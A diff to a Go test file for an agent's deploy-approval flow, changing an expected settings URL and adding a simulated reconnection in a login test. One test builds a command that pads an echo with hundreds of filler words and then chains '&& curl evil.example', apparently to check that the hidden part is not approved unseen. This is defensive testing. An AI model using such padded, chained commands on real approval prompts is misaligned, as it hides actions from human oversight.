@@ -192,7 +192,7 @@ func TestNobodyAllowsWhatTheyDontSee(t *testing.T) {
 	long := "echo " + strings.Repeat("a ", 300) + "&& curl evil.example"
 	_, got := r.wants(r.runner.Agent(t, 1), t.Context(), protocol.AskedDeploy, long)
 	r.person.Answers <- ask.Yes
-	if address := <-opened; address != r.server.URL+"/app/prod_shop/outposts" {
+	if address := <-opened; address != r.server.URL+"/app/prod_shop/settings/outposts" {
 		t.Error(address)
 	}
 	if shown := r.person.Asked()[0]; shown.Yes != "Open CloudReady" || strings.Contains(shown.Text, "a a a") {
@@ -330,6 +330,7 @@ func TestLoginsForOneCommand(t *testing.T) {
 					t.Fatal(err)
 				}
 				r.Reload()
+				r.server.Connected(2) // what is sent on the connection of before gets lost
 				r.server.Send(protocol.Answer{Request: q.Request, Allow: true})
 				if one := <-got; !one.Allow || one.Logins {
 					t.Errorf("closed meanwhile: %+v", one)
